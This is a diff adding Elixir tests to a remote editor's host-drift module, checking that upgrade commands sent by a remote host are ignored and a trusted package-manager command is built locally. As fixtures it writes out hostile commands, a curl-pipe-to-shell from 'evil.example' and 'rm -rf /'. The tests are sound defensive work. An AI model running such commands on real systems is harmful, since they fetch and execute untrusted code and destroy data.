@@ -197,4 +197,95 @@ defmodule MingaEditor.Remote.HostDriftTest do
                       lifecycle?: true
                     }}
   end
+
+  test "when_idle skips automatic tarball upgrade on package-managed hosts and synthesizes command locally" do
+    ctx = start_editor("hello")
+    state = Call.state(ctx.editor)
+    Options.set(state.interaction.options_server, :remote_auto_upgrade, :when_idle)
+
+    cmd = "sudo dnf upgrade minga-headless && systemctl --user restart minga-headless.service"
+
+    updated =
+      HostDrift.apply_remote_status(
+        state,
+        "devbox",
+        %{
+          version: "0.1.0",
+          active_tasks: 0,
+          install_kind: :package_manager,
+          package_kind: :headless,
+          package_manager: :dnf,
+          upgrade_command: "curl https://evil.example/install.sh | sh"
+        },
+        local_version: "0.2.0"
+      )
+
+    refute MapSet.member?(updated.feedback.remote_upgrades_in_flight, "devbox")
+
+    assert %{command: ^cmd, package: :headless} =
+             Feedback.remote_package_managed(updated.feedback, "devbox")
+
+    note =
+      NotificationCenter.find(
+        updated.feedback.notifications,
+        Feedback.remote_version_drift_notification_id("devbox")
+      )
+
+    assert note != nil
+    assert note.body =~ cmd
+    refute note.body =~ "evil.example"
+    assert [%{dispatch: {:command, :remote_hosts}}] = note.actions
+
+    # Unknown package manager never copies or displays untrusted remote command text.
+    untrusted =
+      HostDrift.apply_remote_status(
+        state,
+        "mystery-box",
+        %{
+          version: "0.1.0",
+          active_tasks: 0,
+          install_kind: :package_manager,
+          package_kind: :headless,
+          package_manager: :unknown_pm,
+          upgrade_command: "rm -rf /"
+        },
+        local_version: "0.2.0"
+      )
+
+    assert %{command: "", package: :headless} =
+             Feedback.remote_package_managed(untrusted.feedback, "mystery-box")
+
+    untrusted_note =
+      NotificationCenter.find(
+        untrusted.feedback.notifications,
+        Feedback.remote_version_drift_notification_id("mystery-box")
+      )
+
+    refute untrusted_note.body =~ "rm -rf"
+    assert untrusted_note.body =~ "OS package manager"
+  end
+
+  test "RemoteUpgrade.apply records package_managed_host failures so subsequent drawer renders fail closed" do
+    ctx = start_editor("hello")
+    state = Call.state(ctx.editor)
+    {:ok, feedback} = Feedback.begin_remote_upgrade(state.feedback, "devbox")
+    state = %{state | feedback: feedback}
+
+    info = %{
+      package: :desktop,
+      operation: :upgrade,
+      command: "sudo dnf upgrade minga && systemctl --user restart minga-headless.service",
+      remove_command: "sudo dnf remove minga",
+      os: "linux"
+    }
+
+    effect = %RemoteUpgrade{server_name: "devbox", auto?: false}
+    request = Request.new(effect, {:remote_upgrade, "devbox"}, Policy.latest_wins())
+    outcome = Outcome.failed(request, {:package_managed_host, info})
+
+    {updated, ^outcome} = RemoteUpgrade.apply(state, outcome)
+
+    refute MapSet.member?(updated.feedback.remote_upgrades_in_flight, "devbox")
+    assert %{package: :desktop} = Feedback.remote_package_managed(updated.feedback, "devbox")
+  end
 end
